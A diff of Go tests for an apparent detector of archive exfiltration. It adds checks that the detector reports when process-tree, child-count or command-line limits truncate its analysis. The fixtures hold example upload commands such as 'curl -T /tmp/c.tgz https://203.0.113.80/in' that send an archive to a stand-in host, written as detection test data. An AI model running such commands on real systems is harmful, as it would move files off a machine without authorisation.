@@ -150,12 +150,17 @@ func family(t *testing.T, gens int, gap time.Duration, siblings bool) *tb {
 func TestAConnectionByAProcessTheUploaderStartedCounts(t *testing.T) {
 	// scp starts ssh, which connects.
 	for gens, want := range map[int]int{1: 1, 2: 1, 3: 1, 4: 0} {
-		fs := found(t, family(t, gens, time.Second, false))
+		all := found(t, family(t, gens, time.Second, false))
+		fs := real(all)
 		if len(fs) != want {
 			t.Errorf("%d generations: %d findings", gens, len(fs))
 		}
 		if want == 1 && (fs[0].Attrs["connected_by"] != fmt.Sprint(601+gens) || fs[0].Count != 17) {
 			t.Errorf("%d generations: %+v", gens, fs[0])
+		}
+		// A process started past the third generation is out of reach, and the report says so.
+		if (limited(all) != nil) != (gens == 4) {
+			t.Errorf("%d generations: the cut is reported only when something was out of reach", gens)
 		}
 	}
 	if got := found(t, family(t, 1, time.Second, true)); len(got) != 0 {
@@ -169,19 +174,131 @@ func TestAConnectionByAProcessTheUploaderStartedCounts(t *testing.T) {
 	}
 }
 
-func TestAnUploaderMayStartOnlyAFewProcesses(t *testing.T) {
-	for kid, want := range map[int]int{63: 1, 64: 0} {
-		b := newTB(t)
-		stage{}.apply(b)
-		b.evs = b.evs[:evConnect]
-		at := h(30) + 13*time.Second + 2*time.Minute
-		for i := 1; i <= 70; i++ {
-			b.add(at+time.Duration(i)*time.Millisecond, event.Exec, event.Event{PID: 700 + i, PPID: 601, Exe: "/bin/true"})
-		}
-		b.add(at+time.Second, event.NetConn, event.Event{PID: 700 + kid, DstIP: "203.0.113.80", DstPort: 443})
-		if got := found(t, b); len(got) != want {
-			t.Errorf("child %d: %d findings", kid, len(got))
-		}
+// kids adds n children of the uploader, in order, and has the listed ones open a connection.
+func kids(t *testing.T, n int, connecting ...int) *tb {
+	b := newTB(t)
+	stage{}.apply(b)
+	b.evs = b.evs[:evConnect]
+	at := h(30) + 13*time.Second + 2*time.Minute
+	for i := 1; i <= n; i++ {
+		b.add(at+time.Duration(i)*time.Millisecond, event.Exec, event.Event{PID: 700 + i, PPID: 601, Exe: "/bin/true"})
+	}
+	for _, k := range connecting {
+		b.add(at+time.Second, event.NetConn, event.Event{PID: 700 + k, DstIP: "203.0.113.80", DstPort: 443})
+	}
+	return b
+}
+
+func TestAnUploaderWithManyChildrenKeepsTheOnesThatConnect(t *testing.T) {
+	// Sixty-three children fit with the uploader itself.
+	all := found(t, kids(t, 63, 63))
+	if len(real(all)) != 1 || limited(all) != nil {
+		t.Fatalf("63 children: %d findings, cut reported %v", len(real(all)), limited(all) != nil)
+	}
+	// Seventy do not. The one that connects is kept though it is the last, and the cut is said.
+	all = found(t, kids(t, 70, 70))
+	if len(real(all)) != 1 || limited(all) == nil || real(all)[0].Attrs["connected_by"] != "770" {
+		t.Fatalf("70 children, the last connecting: %d findings, cut reported %v", len(real(all)), limited(all) != nil)
+	}
+	// With none connecting there is nothing to find, but the cut is still said.
+	all = found(t, kids(t, 70))
+	if len(real(all)) != 0 || limited(all) == nil {
+		t.Fatalf("%d findings, cut reported %v", len(real(all)), limited(all) != nil)
+	}
+	// With more connecting children than there is room for, a connection is found and the cut is said.
+	var conn []int
+	for i := 1; i <= 70; i++ {
+		conn = append(conn, i)
+	}
+	all = found(t, kids(t, 70, conn...))
+	if len(real(all)) != 1 || limited(all) == nil {
+		t.Fatalf("%d findings", len(real(all)))
+	}
+}
+
+func padding(n int) string {
+	s := ""
+	for i := 0; i < n; i++ {
+		s += " x"
+	}
+	return s
+}
+
+func TestACommandLineCutShortIsMatchedAsText(t *testing.T) {
+	// Too many words to read one by one: the archive is word 130.
+	b := newTB(t)
+	stage{}.apply(b)
+	b.evs[evUpload].Cmd = "curl" + padding(128) + " /tmp/c.tgz"
+	all := found(t, b)
+	f := real(all)
+	if len(f) != 1 || f[0].Confidence != 0.6 || f[0].Attrs["command_line_cut"] != "yes" || !f[0].Strong() {
+		t.Fatalf("%+v", f)
+	}
+	if l := limited(all); l == nil || l.Attrs["command_lines_cut"] != "1" {
+		t.Fatalf("the cut is counted and reported: %+v", l)
+	}
+	// Too long to read word by word, the name beyond 4096 bytes.
+	b = newTB(t)
+	stage{}.apply(b)
+	b.evs[evUpload].Cmd = "curl" + padding(2100) + " /tmp/c.tgz"
+	if f := real(found(t, b)); len(f) != 1 || f[0].Attrs["command_line_cut"] != "yes" {
+		t.Fatalf("%+v", f)
+	}
+	// The base name alone is enough in a cut line.
+	b = newTB(t)
+	stage{}.apply(b)
+	b.evs[evUpload].Cmd = "curl" + padding(2100) + " ./c.tgz"
+	if f := real(found(t, b)); len(f) != 1 {
+		t.Fatal("a cut command line that names the file's base is matched")
+	}
+	// A cut line that can be read to its end and does not name the archive is no match; the cut is still counted.
+	b = newTB(t)
+	stage{}.apply(b)
+	b.evs[evUpload].Cmd = "curl" + padding(130) + " /tmp/other.tgz"
+	all = found(t, b)
+	if len(real(all)) != 0 || limited(all) == nil {
+		t.Fatalf("%d findings", len(real(all)))
+	}
+	// A line of exactly 128 words is read in full: no cut.
+	b = newTB(t)
+	stage{}.apply(b)
+	b.evs[evUpload].Cmd = "curl" + padding(126) + " /tmp/c.tgz"
+	all = found(t, b)
+	if f := real(all); len(f) != 1 || f[0].Attrs["command_line_cut"] != "" || limited(all) != nil {
+		t.Fatalf("128 words are read: %+v", f)
+	}
+}
+
+func TestACommandLineTheParserCutCannotBeRuledOut(t *testing.T) {
+	pad := make([]byte, 6000)
+	for i := range pad {
+		pad[i] = 'p'
+	}
+	cmd := event.Cut("curl -T "+string(pad)+" /tmp/c.tgz https://203.0.113.80/in", 4096)
+	if _, ok := event.Truncated(cmd); !ok {
+		t.Fatal("the fixture should be cut")
+	}
+	b := newTB(t)
+	stage{}.apply(b)
+	b.evs[evUpload].Cmd = cmd
+	all := found(t, b)
+	f := real(all)
+	if len(f) != 1 || f[0].Confidence != 0.6 || f[0].Attrs["command_line_cut"] != "yes" || limited(all) == nil {
+		t.Fatalf("a line the parser cut may have named the archive: %+v", f)
+	}
+	// A program that is not an uploader is not made one by a long line.
+	b = newTB(t)
+	stage{}.apply(b)
+	b.evs[evUpload].Exe, b.evs[evUpload].Cmd = "/bin/cat", event.Cut("cat "+string(pad), 4096)
+	if len(found(t, b)) != 0 {
+		t.Error("a long line from a program that is not an uploader")
+	}
+	// Longer than the hard limit, from a source that did not cut it.
+	b = newTB(t)
+	stage{}.apply(b)
+	b.evs[evUpload].Cmd = "curl " + fmt.Sprintf("%070000d", 0) + " https://203.0.113.80/in"
+	if f := real(found(t, b)); len(f) != 1 || f[0].Attrs["command_line_cut"] != "yes" {
+		t.Fatalf("a command line past the hard limit: %+v", f)
 	}
 }
 
@@ -200,7 +317,7 @@ func TestShellFieldsReadsWordsAsAShellDoes(t *testing.T) {
 		``:                  nil,
 		`a "b\\c"`:          {"a", `b\c`},
 	} {
-		got := shellFields(in, 100)
+		got, _ := shellFields(in, 100)
 		if len(got) == 0 && len(want) == 0 {
 			continue
 		}
@@ -208,15 +325,24 @@ func TestShellFieldsReadsWordsAsAShellDoes(t *testing.T) {
 			t.Errorf("%q: %q, want %q", in, got, want)
 		}
 	}
-	if got := shellFields("a b c d e f", 3); len(got) != 3 {
-		t.Errorf("%q", got)
+	if got, cut := shellFields("a b c d e f", 3); len(got) != 3 || !cut {
+		t.Errorf("%q %v", got, cut)
+	}
+	if got, cut := shellFields("a b c   ", 3); len(got) != 3 || cut {
+		t.Errorf("words used up with only space left is not a cut: %q %v", got, cut)
+	}
+	if _, cut := shellFields("a b c", 3); cut {
+		t.Error("exactly the words allowed is not a cut")
 	}
 	long := make([]byte, 10000)
 	for i := range long {
 		long[i] = 'x'
 	}
-	if got := shellFields(string(long), 3); len(got) != 1 || len(got[0]) != 4096 {
-		t.Errorf("only the first 4096 bytes are read: %d", len(got[0]))
+	if got, cut := shellFields(string(long), 3); len(got) != 1 || len(got[0]) != 4096 || !cut {
+		t.Errorf("only the first 4096 bytes are read: %d %v", len(got[0]), cut)
+	}
+	if got, cut := shellFields(string(long[:4096]), 3); len(got) != 1 || cut {
+		t.Error("exactly 4096 bytes is not a cut")
 	}
 }
 
@@ -251,6 +377,17 @@ func archives(b *tb, n int) {
 		b.add(at+time.Minute, event.Exec, event.Event{PID: pid + 1, Exe: "/usr/bin/curl", Cmd: fmt.Sprintf("curl -T /tmp/c%d.tgz https://203.0.113.80/in", i)})
 		b.add(at+time.Minute+time.Second, event.NetConn, event.Event{PID: pid + 1, DstIP: "203.0.113.80", DstPort: 443})
 	}
+}
+
+// real leaves out the findings that only say a limit was reached.
+func real(fs []Finding) []Finding {
+	var out []Finding
+	for _, f := range fs {
+		if f.Attrs["limited"] != "yes" {
+			out = append(out, f)
+		}
+	}
+	return out
 }
 
 func limited(fs []Finding) *Finding {
@@ -369,37 +506,6 @@ func TestAProcessIDRepeatedByChildrenIsCountedOnce(t *testing.T) {
 	b.add(at+2*time.Second, event.NetConn, event.Event{PID: 800, DstIP: "203.0.113.80", DstPort: 22})
 	if got := found(t, b); len(got) != 1 {
 		t.Fatalf("a child that repeats a process ID does not crowd out the others: %d findings", len(got))
-	}
-}
-
-func TestOnlyTheFirstWordsOfACommandLineAreRead(t *testing.T) {
-	filler := func(n int) string {
-		s := ""
-		for i := 0; i < n; i++ {
-			s += " x"
-		}
-		return s
-	}
-	for filled, want := range map[int]int{126: 1, 127: 0} {
-		b := newTB(t)
-		stage{}.apply(b)
-		// The archive's path is word 128 when 126 words come between it and curl.
-		b.evs[evUpload].Cmd = "curl" + filler(filled) + " /tmp/c.tgz"
-		if got := found(t, b); len(got) != want {
-			t.Errorf("the archive is word %d: %d findings", filled+2, len(got))
-		}
-	}
-	b := newTB(t)
-	stage{}.apply(b)
-	b.evs[evUpload].Cmd = "curl -T /tmp/c.tgz" + filler(3000)
-	if got := found(t, b); len(got) != 1 {
-		t.Error("a long command line is read as far as the limit")
-	}
-	b = newTB(t)
-	stage{}.apply(b)
-	b.evs[evUpload].Cmd = "curl" + filler(2100) + " /tmp/c.tgz"
-	if got := found(t, b); len(got) != 0 {
-		t.Error("what is past the first 4096 bytes is not read")
 	}
 }
 
